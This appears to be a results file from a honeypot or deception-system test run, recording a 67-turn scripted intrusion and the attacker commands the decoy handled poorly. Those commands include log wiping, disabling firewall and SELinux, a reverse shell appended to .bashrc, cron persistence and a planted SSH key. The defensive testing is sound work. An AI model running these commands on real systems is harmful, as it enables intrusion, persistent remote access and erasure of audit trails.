@@ -1,0 +1,201 @@
+{
+  "role": "baiter",
+  "battery": "deploy\\demo\\rounds\\round_c_baiter.txt",
+  "turns": 67,
+  "wall_seconds": 5.3,
+  "actions": {
+    "expose_system_inventory": 16,
+    "expose_shell": 7,
+    "expose_credential_store": 13,
+    "offer_network_path": 10,
+    "present_persistence_hook": 11,
+    "degrade_defences": 10
+  },
+  "distinct_actions": [
+    "degrade_defences",
+    "expose_credential_store",
+    "expose_shell",
+    "expose_system_inventory",
+    "offer_network_path",
+    "present_persistence_hook"
+  ],
+  "posture_trajectory": [
+    "benign",
+    "benign",
+    "benign",
+    "benign",
+    "benign",
+    "suspicious",
+    "suspicious",
+    "suspicious",
+    "suspicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious",
+    "malicious"
+  ],
+  "deception_turns": 67,
+  "exposures_start": [],
+  "exposures_end": [
+    "credentials",
+    "degraded_defences",
+    "inventory",
+    "network_path",
+    "persistence",
+    "shell_history"
+  ],
+  "exposures_added": [
+    "credentials",
+    "degraded_defences",
+    "inventory",
+    "network_path",
+    "persistence",
+    "shell_history"
+  ],
+  "flags": [
+    {
+      "index": 6,
+      "command": "ping -c1 10.0.0.5",
+      "flags": "MISS:command not found;MISS:not found"
+    },
+    {
+      "index": 15,
+      "command": "su deploy",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 22,
+      "command": "setenforce 0",
+      "flags": "MISS:command not found;MISS:not found"
+    },
+    {
+      "index": 23,
+      "command": "iptables -F",
+      "flags": "MISS:command not found;MISS:not found"
+    },
+    {
+      "index": 24,
+      "command": "history -c",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 25,
+      "command": "> /var/log/auth.log",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 26,
+      "command": "rm -f /var/log/syslog",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 28,
+      "command": "killall rsyslogd",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 31,
+      "command": "find / -name \"*.pem\" -o -name \"id_rsa\" 2>/dev/null",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 34,
+      "command": "mkdir -p /root/stage",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 35,
+      "command": "echo loot > /root/stage/loot.txt",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 36,
+      "command": "tar czf /root/stage/loot.tgz /root/stage 2>&1",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 37,
+      "command": "gzip /root/stage/loot.txt 2>&1",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 46,
+      "command": "echo \"* * * * * /root/stage/loot.sh\" >> /var/spool/cron/crontabs/root",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 47,
+      "command": "echo \"bash -i >& /dev/tcp/10.0.0.5/4444 0>&1\" >> /root/.bashrc",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 48,
+      "command": "echo 'export PATH=/root/stage:$PATH' >> /root/.profile",
+      "flags": "EMPTY_REPLY"
+    },
+    {
+      "index": 53,
+      "command": "at now + 1 minute 2>&1",
+      "flags": "MISS:command not found;MISS:not found"
+    },
+    {
+      "index": 54,
+      "command": "echo \"ssh-rsa AAAA attacker@evil\" >> /root/.ssh/authorized_keys",
+      "flags": "EMPTY_REPLY"
+    }
+  ]
+}
